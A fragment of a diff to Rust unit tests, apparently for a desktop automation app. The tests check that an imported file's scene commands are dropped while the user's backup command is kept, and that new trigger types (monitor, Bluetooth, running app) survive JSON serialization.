         assert_eq!(read.sections, [Section::Weather, Section::Script(5)]);
         assert_eq!(read.placement, [(Section::Weather, 0), (Section::Script(5), 2)]);
+        // The file's scenes without their commands; the user's own backups' one kept.
+        assert_eq!((read.scenes.len(), read.scenes[0].command.as_deref()), (1, None));
+        assert_eq!(read.backup_custom_cmd, "restic snapshots");
     }
 
     #[test]
@@ -1626,6 +2023,10 @@ mod tests {
             Trigger::PluggedIn,
             Trigger::Unplugged,
             Trigger::WifiConnected("Home-WiFi".into()),
+            Trigger::MonitorConnected("DP-1".into()),
+            Trigger::MonitorDisconnected(String::new()),
+            Trigger::BluetoothConnected("Headphones".into()),
+            Trigger::AppRunning("obs".into()),
         ];
         let json = serde_json::to_string(&triggers).unwrap();
         let back: Vec<Trigger> = serde_json::from_str(&json).unwrap();
